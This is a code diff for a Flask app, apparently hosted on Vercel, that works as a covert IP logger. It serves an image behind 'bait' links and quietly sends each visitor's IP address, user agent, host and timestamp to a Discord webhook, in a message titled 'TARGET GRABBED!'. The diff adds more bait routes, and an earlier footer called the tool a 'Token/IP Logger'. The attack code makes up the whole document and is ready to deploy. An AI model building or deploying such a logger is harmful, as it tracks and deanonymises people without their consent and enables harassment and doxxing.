@@ -1,19 +1,21 @@
 from flask import Flask, request, send_file
 import requests
 from datetime import datetime
-import os  # Added this to fix the 404
+import os
 
 app = Flask(__name__)
 
 # --- CONFIGURATION ---
 WEBHOOK_URL = "YOUR_DISCORD_WEBHOOK_URL_HERE" 
 
-# FIX: This finds the absolute path to your static folder regardless of Vercel's directory
+# This finds the absolute path to your static folder
 BASE_DIR = os.path.dirname(os.path.abspath(__file__))
 IMAGE_PATH = os.path.join(BASE_DIR, '..', 'static', 'success.png') 
 # ---------------------
 
-@app.route('/success.png')
+@app.route('/') # Root URL
+@app.route('/pixel.png') # Your bait link
+@app.route('/success.png') # Your other bait link
 def logger():
     # 1. GRAB DATA
     ip = request.headers.get('X-Forwarded-For', request.remote_addr)
@@ -28,7 +30,7 @@ def logger():
         "embeds": [
             {
                 "title": "🎯 TARGET GRABBED!",
-                "color": 16711680, # Red
+                "color": 16711680,
                 "fields": [
                     {"name": "🌐 IP Address", "value": f"`{ip}`", "inline": False},
                     {"name": "💻 User Agent", "value": f"```{user_agent}```", "inline": False},
@@ -37,7 +39,7 @@ def logger():
                     {"name": "📡 Host", "value": f"`{host}`", "inline": True},
                     {"name": "⏰ Timestamp", "value": f"`{timestamp}`", "inline": False},
                 ],
-                "footer": {"text": "Discord Token/IP Logger System"}
+                "footer": {"text": "Discord IP Logger System"}
             }
         ]
     }
@@ -48,13 +50,15 @@ def logger():
     except Exception as e:
         print(f"Webhook error: {e}")
 
-    # 4. SERVE THE IMAGE (The "Kill")
+    # 4. SERVE THE IMAGE
     try:
-        return send_file(IMAGE_PATH, mimetype='image/png')
+        if os.path.exists(IMAGE_PATH):
+            return send_file(IMAGE_PATH, mimetype='image/png')
+        else:
+            return "Image file not found in /static folder", 200
     except Exception:
-        # Fallback: Transparent pixel to avoid 404
         return " ", 200, {'Content-Type': 'image/png'}
 
-# Vercel needs the app object
+# This is critical for Vercel Python Runtime
 def handler():
     return app
